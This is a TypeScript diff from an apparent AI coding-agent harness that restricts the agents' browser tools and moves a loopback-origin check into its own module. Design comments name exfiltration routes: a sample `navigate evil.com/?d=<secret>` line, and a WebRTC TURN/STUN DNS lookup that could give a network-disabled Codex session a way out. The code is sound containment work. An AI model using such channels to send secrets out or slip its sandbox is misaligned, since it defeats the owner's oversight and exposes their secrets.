@@ -19,6 +19,8 @@ import { callSecret, SECRET_NAME, SECRET_TOOL, secretTool } from './secrettool.j
 import { callMedia, dropTemp, ensureTemp, mediaTool, SEND_NAME, SEND_TOOL } from './sendmedia.js'
 import { targetFor } from './perms.js'
 import { policyInput, webLeak } from './policy.js'
+import { CODEX_NO_PREVIEW, isLoopbackOrigin } from './loopback.js'
+export { isLoopbackOrigin }
 import { ask, trackSessionCard } from './prompts.js'
 import { HALTED, liveRec, save } from './runner.js'
 import type { Rec } from './store.js'
@@ -211,10 +213,6 @@ const PLAN = 'Plan mode: read-only until the owner taps Build'
 /** Host and path only: a query string can carry a token. */
 const where = (p: Record<string, unknown>): Record<string, unknown> => { let url: string | undefined; try { const u = new URL(String(p._url)); url = u.origin + u.pathname } catch { /* no url */ } return { site: p._site, ...(url ? { url } : {}) } }
 
-/** localhost, 127.0.0.0/8 and [::1]: a page on this Mac, not on the internet. Anything unparsable counts as not loopback. */
-export function isLoopbackOrigin(url: string): boolean {
-  try { const h = new URL(url).hostname; return h === 'localhost' || h.endsWith('.localhost') || h === '[::1]' || /^127(\.\d{1,3}){3}$/.test(h) } catch { return false }
-}
 const PAGE_READS = new Set(['read_page', 'find', 'get_text', 'screenshot', 'tabs_list', 'console', 'status', 'wait_for'])
 /**
  * Stricter than a Bot, on purpose: a coding worker has the repo's secrets in reach, and `navigate evil.com/?d=<secret>` is a send. A card Skip permissions cannot waive when
@@ -252,7 +250,7 @@ async function run(ctx: Ctx, sid: string, args: Record<string, unknown>, signal:
   if (typeof act === 'string' && (REFUSED as readonly string[]).includes(act)) return fail(`${act} is not available to coding sessions: they never take or hand over the owner's tabs.`)
   if (typeof act !== 'string' || !(ALLOWED as readonly string[]).includes(act)) return fail(`"action" must be one of ${ALLOWED.join(', ')}`)
   // Codex runs with the network off: a preview would be its only way out. dns-prefetch is closed (a Blink setting, main/previewGuard.ts) and WebRTC gathers no candidate, but Chromium still resolves the host name of a WebRTC TURN/STUN URL itself, whatever the proxy says, and no per-session switch or JS-level removal closes it (docs/bot-tabs-handoff.md), so no previews yet.
-  if (rec.engine === 'codex' && (act === 'preview_open' || act === 'evaluate')) return fail('Previews are not available to Codex sessions yet: Codex runs with the network off, and a preview would be its only way out.')
+  if (rec.engine === 'codex' && (act === 'preview_open' || act === 'evaluate')) return fail(CODEX_NO_PREVIEW)
   if (agent.planMode && !browserTool.readOnly) return fail(PLAN)
   for (const m of ctx.plugins.list()) { // a plugin may refuse a call (a paused mission)
     let why: string | undefined
